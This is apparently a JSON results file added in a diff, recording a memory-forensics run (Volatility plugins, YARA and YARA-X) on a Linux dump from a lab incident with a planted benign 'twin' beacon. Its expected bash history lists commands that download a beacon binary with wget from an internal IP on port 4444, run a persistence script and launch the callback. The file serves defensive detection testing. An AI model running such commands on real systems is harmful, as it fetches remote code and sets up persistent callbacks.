@@ -1,0 +1,218 @@
+{
+  "analyst_location": "boxd-host (twin-b); analysis ran on the host, not an isolated analyst OCI machine",
+  "analyst_machine_id": "twin-b",
+  "banner_match": true,
+  "dump_path": "/home/boxd/cases/v127-inc-1/evidence/mem.lime",
+  "dump_sha256": "a996a63b3bd9133d5c116e44408c3900c6eb592cdb0c13b81d6f444eb85aa7f3",
+  "dump_size_bytes": 2143334496,
+  "findings": {
+    "banner": "0x6d5c4a8\tLinux version 6.12.122+deb13-cloud-amd64 (debian-kernel@lists.debian.org) (x86_64-linux-gnu-gcc-14 (Debian 14.2.0-19) 14.2.0, GNU ld (GNU Binutils for Debian) 2.44) #1 SMP PREEMPT_DYNAMIC Debian 6.12.122-1 (2026-12-15)",
+    "banner_expect": "Linux version 6.12.122+deb13-cloud-amd64",
+    "banner_match": true,
+    "bash_expect": [
+      "wget -qO /tmp/beacon http://10.64.0.2:4444/beacon",
+      "bash /tmp/persistence.sh",
+      "/opt/beacon/beacon --host 10.64.0.2 --port 4444 --attempts 3 --log /var/log/twin-beacon.log",
+      "cat /etc/cron.d/twin-beacon"
+    ],
+    "bash_match": true,
+    "bash_rows": 8,
+    "ground_truth_evaluated": true,
+    "ground_truth_match": true,
+    "header_only_guard": true,
+    "malfind_expected": "empty",
+    "malfind_match": true,
+    "malfind_rows": 0,
+    "pslist_expect": [
+      "beacon",
+      "apache2",
+      "mariadbd"
+    ],
+    "pslist_match": true,
+    "pslist_rows": 109,
+    "sockstat_expect": [],
+    "sockstat_match": null,
+    "sockstat_rows": 233,
+    "yara_agreement": true,
+    "yara_match": true,
+    "yara_rule_expect": "Twin_Benign_Beacon_Strings",
+    "yara_rule_hits": 1,
+    "yara_rules_matched": [
+      "Twin_Benign_Beacon_Strings"
+    ],
+    "yara_string_hits": 70,
+    "yara_strings_expect": [
+      "TWIN_BENIGN_BEACON_MARKER_7f3a9c",
+      "TWIN-BENIGN-BEACON v1"
+    ],
+    "yara_x_match": true,
+    "yara_x_rule_hits": 1,
+    "yara_x_rules_matched": [
+      "Twin_Benign_Beacon_Strings"
+    ],
+    "yara_x_string_hits": 70
+  },
+  "isf_file": "6.12.122+deb13-cloud-amd64.json",
+  "isf_sha256": "dff0c8ea8c075b4502d333caa4f2687e3250f7c83ec25c32c00bfefc730670b3",
+  "ledger": {
+    "entry_hash": "2b2f2568cb4db93ddb337c0898f45a3abe519ff2f292af7e252bfa95c7382d40",
+    "kind": "analysis",
+    "payload_hash": "cf542176406ae9b17605475f20765154f507e6ed5465a58ce998a6596c1428d8",
+    "seq": 5
+  },
+  "output_sha256": "938513c30fc2e883bae1f79f0eba2bb141a8072a17eecd73e585569a5b44164f",
+  "outputs": [
+    {
+      "bytes": 1196,
+      "file": "banners.txt",
+      "sha256": "8cbaddddc7faa19155d61b2cf09f3af95f2d7d1ff9cbc27198c32ccb2b38360b"
+    },
+    {
+      "bytes": 790,
+      "file": "bash.txt",
+      "sha256": "443572e205b082162eb0c20cced7ff19e44fdf7c65088475796f86ec4e0a9800"
+    },
+    {
+      "bytes": 97,
+      "file": "malfind.txt",
+      "sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72"
+    },
+    {
+      "bytes": 4629,
+      "file": "psaux.txt",
+      "sha256": "d4a5dc423085c850f3eae74472455d50cd0c0b4cce38f9a366dc908ed0fb93c5"
+    },
+    {
+      "bytes": 9500,
+      "file": "pslist.txt",
+      "sha256": "8de4c2fa6a4f91388e7aa977aa6cd8e018d8950a62a2d55e737281d2aeb031b6"
+    },
+    {
+      "bytes": 26722,
+      "file": "sockstat.txt",
+      "sha256": "9cd6270428123270ab8239ccccea5bad0d5c5eefec43e7337677847d8f85d90b"
+    },
+    {
+      "bytes": 3361,
+      "file": "yara.txt",
+      "sha256": "1958b36ae179f9cf030ee8f04af4ead021567aab53270be83b9cd8cccf8c4781"
+    },
+    {
+      "bytes": 9677,
+      "file": "yara_x.json",
+      "sha256": "54854b42ea56916ac0e16362bcea267e1293bd4f16d6cf1b2cc5532dffae3219"
+    }
+  ],
+  "path": "efi-stock",
+  "peak_rss_kb": 2114148,
+  "plugin_errors": [],
+  "plugin_results": [
+    {
+      "max_rss_kb": 323024,
+      "output_bytes": 1196,
+      "output_file": "banners.txt",
+      "output_sha256": "8cbaddddc7faa19155d61b2cf09f3af95f2d7d1ff9cbc27198c32ccb2b38360b",
+      "plugin": "banners",
+      "rc": 0,
+      "rows": 5,
+      "wall_ms": 13503
+    },
+    {
+      "max_rss_kb": 510200,
+      "output_bytes": 9500,
+      "output_file": "pslist.txt",
+      "output_sha256": "8de4c2fa6a4f91388e7aa977aa6cd8e018d8950a62a2d55e737281d2aeb031b6",
+      "plugin": "linux.pslist",
+      "rc": 0,
+      "rows": 109,
+      "wall_ms": 5260
+    },
+    {
+      "max_rss_kb": 509508,
+      "output_bytes": 4629,
+      "output_file": "psaux.txt",
+      "output_sha256": "d4a5dc423085c850f3eae74472455d50cd0c0b4cce38f9a366dc908ed0fb93c5",
+      "plugin": "linux.psaux",
+      "rc": 0,
+      "rows": 109,
+      "wall_ms": 5151
+    },
+    {
+      "max_rss_kb": 510504,
+      "output_bytes": 790,
+      "output_file": "bash.txt",
+      "output_sha256": "443572e205b082162eb0c20cced7ff19e44fdf7c65088475796f86ec4e0a9800",
+      "plugin": "linux.bash",
+      "rc": 0,
+      "rows": 8,
+      "wall_ms": 4917
+    },
+    {
+      "max_rss_kb": 795284,
+      "output_bytes": 26722,
+      "output_file": "sockstat.txt",
+      "output_sha256": "9cd6270428123270ab8239ccccea5bad0d5c5eefec43e7337677847d8f85d90b",
+      "plugin": "linux.sockstat",
+      "rc": 0,
+      "rows": 233,
+      "wall_ms": 14110
+    },
+    {
+      "max_rss_kb": 843312,
+      "output_bytes": 97,
+      "output_file": "malfind.txt",
+      "output_sha256": "d131e9a444c41ed21dc83831ce93411eb6ce22582fa47a29a34f07b17e996b72",
+      "plugin": "linux.malfind",
+      "rc": 0,
+      "rows": 0,
+      "wall_ms": 28768
+    }
+  ],
+  "plugins": [
+    "banners",
+    "linux.pslist",
+    "linux.psaux",
+    "linux.bash",
+    "linux.sockstat",
+    "linux.malfind"
+  ],
+  "point_id": "pnt_b60c4e279762ed95c322",
+  "rules_file": "twin_beacon.yar",
+  "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+  "volatility_version": "2.28.2",
+  "wall_ms": 74540,
+  "yara": {
+    "binary": "/home/boxd/bin/yara",
+    "binary_sha256": "ddb0887c8c5904b59d31f2d0ac4e3b758d4b54d3903527427b6cf64d2ecfa704",
+    "max_rss_kb": 2107236,
+    "output_file": "yara.txt",
+    "output_sha256": "1958b36ae179f9cf030ee8f04af4ead021567aab53270be83b9cd8cccf8c4781",
+    "rc": 0,
+    "rule_hits": 1,
+    "rules_matched": [
+      "Twin_Benign_Beacon_Strings"
+    ],
+    "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+    "string_hits": 70,
+    "version": "4.6.0",
+    "wall_ms": 2533
+  },
+  "yara_x": {
+    "agreement": true,
+    "binary": "/home/boxd/bin/yr",
+    "binary_sha256": "5f50312c9f838956eff6c394fdcc6b684c9f4c50718e8086baccbb79871644f3",
+    "max_rss_kb": 2114148,
+    "output_bytes": 9677,
+    "output_file": "yara_x.json",
+    "output_sha256": "54854b42ea56916ac0e16362bcea267e1293bd4f16d6cf1b2cc5532dffae3219",
+    "rc": 0,
+    "rule_hits": 1,
+    "rules_matched": [
+      "Twin_Benign_Beacon_Strings"
+    ],
+    "rules_sha256": "76aa63d9cffaaf09781155c37142808b3a10006d69b3d828850dcaef36f8e8d0",
+    "string_hits": 70,
+    "version": "1.25.0",
+    "wall_ms": 273
+  }
+}
